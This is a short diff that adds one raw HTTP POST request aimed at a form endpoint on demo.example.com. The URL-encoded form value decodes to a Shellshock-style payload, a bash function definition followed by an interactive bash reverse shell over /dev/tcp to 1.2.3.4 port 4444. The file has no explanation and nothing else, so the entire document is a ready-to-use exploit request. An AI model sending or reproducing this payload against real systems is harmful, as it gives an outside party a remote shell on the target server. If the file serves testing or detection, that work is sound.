@@ -1,0 +1,7 @@
+POST /submit HTTP/1.1
+Host: demo.example.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 82
+Connection: close
+
+data=%28%29+%7B+%3A%3B%7D%3B+bash+-i+%3E%26+%2Fdev%2Ftcp%2F1.2.3.4%2F4444+0%3E%261
